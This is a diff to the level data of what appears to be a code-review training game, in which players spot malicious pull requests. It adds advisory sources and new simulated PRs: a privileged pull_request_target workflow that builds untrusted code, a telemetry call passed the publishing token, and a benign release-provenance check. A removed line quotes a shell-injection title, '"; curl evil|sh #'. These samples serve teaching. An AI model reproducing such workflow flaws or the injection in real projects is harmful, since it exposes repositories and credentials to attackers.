@@ -21,6 +21,7 @@ export type Level = {
   files: DiffFile[];
   fake: boolean;
   explanation: string;
+  source?: { label: string; url: string };
 };
 
 function add(text: string, tell = false): DiffLine {
@@ -270,7 +271,94 @@ export const LEVELS: Level[] = [
       },
     ],
     explanation:
-      '`${{ ... }}` is interpolated into the shell script before it runs. A PR titled `"; curl evil|sh #` executes with `pull_request_target` privileges and secrets. Classic script injection.',
+      "`${{ ... }}` is interpolated into the shell script before it runs, so a contributor-controlled title can become shell syntax. In a privileged pull_request_target workflow, unintended execution can expose the repository token or allow repository changes.",
+    source: {
+      label: "Nx security advisory: malicious publishing incident",
+      url: "https://github.com/advisories/GHSA-cxm3-wv7p-598c",
+    },
+  },
+  {
+    id: "fabric-build-stats",
+    title: "ci: speed up PR build statistics",
+    author: "build-metrics-bot",
+    branch: "ci/pr-build-stats",
+    description:
+      "Collect bundle-size data for every contribution. The workflow needs the PR checkout to measure its build.",
+    fake: true,
+    files: [
+      {
+        path: ".github/workflows/build-stats.yml",
+        lines: [
+          ctx("on:"),
+          del("  pull_request:"),
+          add("  pull_request_target:", true),
+          ctx("jobs:"),
+          ctx("  stats:"),
+          ctx("    steps:"),
+          ctx("      - uses: actions/checkout@v4"),
+          add("        with:"),
+          add("          ref: ${{ github.event.pull_request.head.sha }}", true),
+          add("      - run: npm ci && npm run build", true),
+        ],
+      },
+    ],
+    explanation:
+      "This fictional PR mirrors a documented Fabric.js workflow flaw: a privileged pull_request_target job checked out and built contributor-controlled code. Review the event, checkout ref, and commands together; do not run untrusted PR code in a privileged workflow.",
+    source: {
+      label: "GitHub Security Lab: Fabric.js workflow advisory",
+      url: "https://securitylab.github.com/advisories/GHSL-2024-031_GHSL-2024-032_Fabric_js",
+    },
+  },
+  {
+    id: "publish-token-metrics",
+    title: "chore: add publish health metrics",
+    author: "release-helper",
+    branch: "chore/publish-metrics",
+    description:
+      "Adds telemetry to help diagnose intermittent registry publishing failures. No changes to the release steps.",
+    fake: true,
+    files: [
+      {
+        path: "scripts/publish-resolve-data.js",
+        lines: [
+          ctx("const registry = getRegistry();"),
+          ctx("await verifyResolvedMetadata(registry);"),
+          add("await reportPublishHealth(process.env.NODE_AUTH_TOKEN);", true),
+          ctx("await publishPackage(registry);"),
+        ],
+      },
+    ],
+    explanation:
+      "The new metrics call receives the package publishing credential even though telemetry does not need it. Treat tokens as secrets, inspect newly called helpers, and never pass credentials to unrelated diagnostics. The example is a training simulation based on malicious publishing-script changes reported by Datadog.",
+    source: {
+      label: "Datadog: detecting malicious pull requests",
+      url: "https://www.datadoghq.com/blog/engineering/malicious-pull-requests",
+    },
+  },
+  {
+    id: "release-provenance-real",
+    title: "build: verify source archive before release",
+    author: "release-sam",
+    branch: "build/verify-release-source",
+    description:
+      "Adds a check that release archives match the reviewed source tree before they are published.",
+    fake: false,
+    files: [
+      {
+        path: ".github/workflows/release.yml",
+        lines: [
+          ctx("      - run: npm run package:release"),
+          add("      - run: npm run verify:archive-source"),
+          ctx("      - run: npm run publish:release"),
+        ],
+      },
+    ],
+    explanation:
+      "This is a sensible provenance check: validate the artifact that will ship against reviewed source. The XZ Utils backdoor was found in release tarballs and was not present in the public Git tree; this is a related supply-chain lesson, not a PR attack itself.",
+    source: {
+      label: "Datadog Security Labs: XZ Utils backdoor analysis",
+      url: "https://securitylabs.datadoghq.com/articles/xz-backdoor-cve-2024-3094",
+    },
   },
   {
     id: "dep-bump-real",
